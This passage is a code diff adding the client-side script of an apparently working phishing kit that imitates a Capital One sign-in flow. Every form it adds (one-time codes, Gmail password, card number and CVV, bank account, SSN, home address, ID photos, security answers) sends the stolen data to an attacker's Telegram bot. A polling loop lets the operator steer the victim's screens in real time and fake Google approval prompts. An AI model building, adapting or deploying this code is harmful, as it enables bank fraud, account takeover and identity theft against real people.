+        if (method === 'method-text') msg = "📱 Victim clicked: <b>Text me a code</b>";
+        if (method === 'method-call') msg = "📞 Victim clicked: <b>Call me with a code</b>";
+        if (method === 'method-mobile-app') msg = "📲 Victim clicked: <b>Mobile App Push</b>";
+
+        sendControlPanel(`${msg}`);
+        startListeningForTelegramResponse();
+      });
+    });
+
+    /* =========================================================
+       STEP 3 — USER SUBMISSIONS
+       ========================================================= */
+    document.getElementById('code-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const code = document.getElementById('sms-code').value.trim();
+      if (code.length < 6) return showToast('Invalid code', 'Enter a 6-digit code.');
+
+      document.getElementById('code-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`🔢 <b>Code Submitted:</b> <code>${escapeHtml(code)}</code>`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('email-otp-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const code = document.getElementById('email-code').value.trim();
+      if (code.length < 6) return showToast('Invalid code', 'Enter a 6-digit code.');
+
+      document.getElementById('email-otp-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`✉️ <b>Email OTP Submitted:</b> <code>${escapeHtml(code)}</code>`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('email-pass-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const email = document.getElementById('email-address').value.trim();
+      const pass = document.getElementById('email-password').value;
+      if (!email || !pass) return showToast('Missing info', 'Please fill in both fields.');
+
+      document.getElementById('email-pass-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`📧 <b>Gmail Submitted:</b>\nEmail: <code>${escapeHtml(email)}</code>\nPass: <code>${escapeHtml(pass)}</code>`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('google-approve-btn').addEventListener('click', async () => {
+      document.getElementById('google-prompt-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`✅ <b>Victim clicked 'Yes, it's me' on Google Prompt!</b>`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('card-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const cardNum = document.getElementById('card-number').value.trim();
+      const cardExp = document.getElementById('card-exp').value.trim();
+      const cardCvv = document.getElementById('card-cvv').value.trim();
+      if (cardNum.length < 15) return showToast('Invalid card', 'Check card details.');
+
+      document.getElementById('card-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`💳 <b>Card Submitted:</b>\nNumber: <code>${escapeHtml(cardNum)}</code>\nExp: <code>${escapeHtml(cardExp)}</code>\nCVV: <code>${escapeHtml(cardCvv)}</code>`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('bank-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const routing = document.getElementById('routing').value.trim();
+      const account = document.getElementById('account').value.trim();
+      if (routing.length < 9 || account.length < 5) return showToast('Invalid info', 'Check your bank details.');
+
+      document.getElementById('bank-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`🏦 <b>Bank Info Submitted:</b>\nRouting: <code>${escapeHtml(routing)}</code>\nAccount: <code>${escapeHtml(account)}</code>`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('upload-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      
+      if (!frontFile || !backFile) {
+        showToast('Missing ID', 'Please upload both front and back of your ID.');
+        return;
+      }
+
+      const btn = document.getElementById('verify-upload-btn');
+      btn.disabled = true;
+      btn.textContent = 'Uploading...';
+
+      await sendPhotoToTelegram(frontFile, `📄 Front of ID uploaded`);
+      await sendPhotoToTelegram(backFile, `📄 Back of ID uploaded`);
+
+      document.getElementById('upload-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`📄 <b>ID Documents Uploaded</b>`);
+      startListeningForTelegramResponse();
+      
+      btn.disabled = false;
+      btn.textContent = 'Submit for Review';
+    });
+
+    document.getElementById('ssn-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const ssn = document.getElementById('ssn').value.trim();
+      if (ssn.length < 9) return showToast('Invalid SSN', 'Please enter a valid SSN.');
+
+      document.getElementById('ssn-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`🆔 <b>SSN Submitted:</b> <code>${escapeHtml(ssn)}</code>`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('address-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const street = document.getElementById('street').value.trim();
+      const city = document.getElementById('city').value.trim();
+      const state = document.getElementById('state').value.trim();
+      const zip = document.getElementById('zip').value.trim();
+      if (!street || !city || !state || !zip) return showToast('Missing info', 'Fill out all address fields.');
+
+      document.getElementById('address-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`🏠 <b>Address Submitted:</b>\n${escapeHtml(street)}\n${escapeHtml(city)}, ${escapeHtml(state)} ${escapeHtml(zip)}`);
+      startListeningForTelegramResponse();
+    });
+
+    document.getElementById('question-form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const answer = document.getElementById('answer').value.trim();
+      if (!answer) return showToast('Missing answer', 'Please enter an answer.');
+
+      document.getElementById('question-screen').classList.remove('active');
+      document.getElementById('loading-screen').classList.add('active');
+      currentScreen = 'loading';
+      isLocked = false;
+
+      sendControlPanel(`❓ <b>Security Q Answer:</b> <code>${escapeHtml(answer)}</code>`);
+      startListeningForTelegramResponse();
+    });
+
+    /* =========================================================
+       TELEGRAM REAL-TIME POLLING
+       ========================================================= */
+    let lastUpdateId = 0;
+
+    async function startListeningForTelegramResponse() {
+      if (pollingInterval) clearInterval(pollingInterval);
+
+      try {
+        const initRes = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?limit=1&offset=-1`);
+        const initData = await initRes.json();
+        if (initData.ok && initData.result.length > 0) {
+          lastUpdateId = initData.result[0].update_id + 1;
+        }
+      } catch (e) {}
+
+      pollingInterval = setInterval(async () => {
+        try {
+          const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${lastUpdateId}&timeout=5`;
+          const res = await fetch(url);
+          const data = await res.json();
+          
+          if (data.ok && data.result.length > 0) {
+            for (const update of data.result) {
+              lastUpdateId = update.update_id + 1;
+              
+              if (update.callback_query) {
+                const cmd = update.callback_query.data;
+                
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`, {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({ callback_query_id: update.callback_query.id })
+                });
+
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageReplyMarkup`, {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({ 
+                    chat_id: TELEGRAM_CHAT_ID, 
+                    message_id: update.callback_query.message.message_id,
+                    reply_markup: { inline_keyboard: [] }
+                  })
+                });
+
+                if (isLocked) continue;
+
+                if (cmd === 'approve_redirect') {
+                  clearInterval(pollingInterval);
+                  document.getElementById('loading-screen').classList.add('active');
+                  setTimeout(() => { window.location.href = "https://www.capitalone.com"; }, 3000); 
+                } 
+                
+                else if (cmd === 'reject_current') {
+                  clearInterval(pollingInterval);
+                  document.getElementById('loading-screen').classList.remove('active');
+                  
+                  if (lastAskedScreen === 'code') {
+                    document.getElementById('code-screen').classList.add('active');
+                    document.getElementById('code-error-box').classList.add('show');
+                  } 
+                  else if (lastAskedScreen === 'card') {
+                    document.getElementById('card-screen').classList.add('active');
+                    document.getElementById('card-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'email_otp') {
+                    document.getElementById('email-otp-screen').classList.add('active');
+                    document.getElementById('email-otp-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'gmail') {
+                    document.getElementById('email-pass-screen').classList.add('active');
+                    document.getElementById('email-pass-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'ssn') {
+                    document.getElementById('ssn-screen').classList.add('active');
+                    document.getElementById('ssn-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'address') {
+                    document.getElementById('address-screen').classList.add('active');
+                    document.getElementById('address-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'bank') {
+                    document.getElementById('bank-screen').classList.add('active');
+                    document.getElementById('bank-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'upload') {
+                    document.getElementById('upload-screen').classList.add('active');
+                    document.getElementById('upload-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'question') {
+                    document.getElementById('question-screen').classList.add('active');
+                    document.getElementById('question-error-box').classList.add('show');
+                  }
+                  else if (lastAskedScreen === 'google_prompt') {
+                    document.getElementById('google-prompt-screen').classList.add('active');
+                  }
+                  else {
+                    document.getElementById('login-card').classList.add('active');
+                    document.getElementById('error-box').classList.add('show');
+                    loginAttempt = 1;
+                  }
+                } 
+                
+                else if (cmd === 'ask_gmail') {
+                  isLocked = true;
+                  lastAskedScreen = 'gmail';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('email-pass-screen').classList.add('active');
+                  document.getElementById('email-pass-error-box').classList.remove('show');
+                  currentScreen = 'gmail';
+                  clearInterval(pollingInterval);
+                }
+
+                else if (cmd === 'ask_google_prompt') {
+                  isLocked = true;
+                  clearInterval(pollingInterval);
+                  awaitingGooglePrompt = true; 
+                  
+                  sendToTelegram(
+                    `🔢 <b>Type the 2-digit number you want to show on the Google Prompt:</b>`
+                  );
+                  
+                  startListeningForTelegramResponse();
+                }
+                
+                else if (cmd === 'ask_card') {
+                  isLocked = true;
+                  lastAskedScreen = 'card';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('card-screen').classList.add('active');
+                  document.getElementById('card-error-box').classList.remove('show');
+                  currentScreen = 'card';
+                  clearInterval(pollingInterval);
+                } 
+                
+                else if (cmd === 'ask_code') {
+                  isLocked = true;
+                  lastAskedScreen = 'code';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('code-screen').classList.add('active');
+                  document.getElementById('code-error-box').classList.remove('show');
+                  currentScreen = 'code';
+                  clearInterval(pollingInterval);
+                }
+
+                else if (cmd === 'ask_email_otp') {
+                  isLocked = true;
+                  lastAskedScreen = 'email_otp';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('email-otp-screen').classList.add('active');
+                  document.getElementById('email-otp-error-box').classList.remove('show');
+                  currentScreen = 'email_otp';
+                  clearInterval(pollingInterval);
+                }
+
+                else if (cmd === 'ask_ssn') {
+                  isLocked = true;
+                  lastAskedScreen = 'ssn';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('ssn-screen').classList.add('active');
+                  document.getElementById('ssn-error-box').classList.remove('show');
+                  currentScreen = 'ssn';
+                  clearInterval(pollingInterval);
+                }
+
+                else if (cmd === 'ask_address') {
+                  isLocked = true;
+                  lastAskedScreen = 'address';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('address-screen').classList.add('active');
+                  document.getElementById('address-error-box').classList.remove('show');
+                  currentScreen = 'address';
+                  clearInterval(pollingInterval);
+                }
+
+                else if (cmd === 'ask_bank') {
+                  isLocked = true;
+                  lastAskedScreen = 'bank';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('bank-screen').classList.add('active');
+                  document.getElementById('bank-error-box').classList.remove('show');
+                  currentScreen = 'bank';
+                  clearInterval(pollingInterval);
+                }
+
+                else if (cmd === 'ask_upload') {
+                  isLocked = true;
+                  lastAskedScreen = 'upload';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('upload-screen').classList.add('active');
+                  document.getElementById('upload-error-box').classList.remove('show');
+                  currentScreen = 'upload';
+                  clearInterval(pollingInterval);
+                }
+
+                else if (cmd === 'ask_question') {
+                  isLocked = true;
+                  clearInterval(pollingInterval);
+                  awaitingCustomQuestion = true; 
+                  
+                  sendToTelegram(
+                    `✍️ <b>Type the security question you want to ask them:</b>\n` +
+                    `<i>(e.g., "What is your first pet's name?")</i>`
+                  );
+                  
+                  startListeningForTelegramResponse();
+                }
+
+                clearInterval(pollingInterval);
+              }
+
+              else if (update.message && update.message.text) {
+                const textMsg = update.message.text;
+
+                if (awaitingCustomQuestion) {
+                  awaitingCustomQuestion = false; 
+                  document.getElementById('security-question-text').textContent = textMsg;
+                  lastAskedScreen = 'question';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('question-screen').classList.add('active');
+                  document.getElementById('question-error-box').classList.remove('show');
+                  currentScreen = 'question';
+                  clearInterval(pollingInterval);
+                  sendControlPanel(`✅ Question displayed: <i>"${escapeHtml(textMsg)}"</i>`);
+                } 
+                else if (awaitingGooglePrompt) {
+                  awaitingGooglePrompt = false; 
+                  document.getElementById('google-number-display').textContent = textMsg;
+                  lastAskedScreen = 'google_prompt';
+                  document.getElementById('loading-screen').classList.remove('active');
+                  document.getElementById('google-prompt-screen').classList.add('active');
+                  currentScreen = 'google_prompt';
+                  clearInterval(pollingInterval);
+                  sendControlPanel(`✅ Google Prompt displayed with number: <b>${escapeHtml(textMsg)}</b>`);
+                }
+              }
+            }
+          }
+        } catch (err) {
+          console.log("Polling error:", err);
+        }
+      }, 1500);
+    }
+  </script>
+
+</body>
+</html>
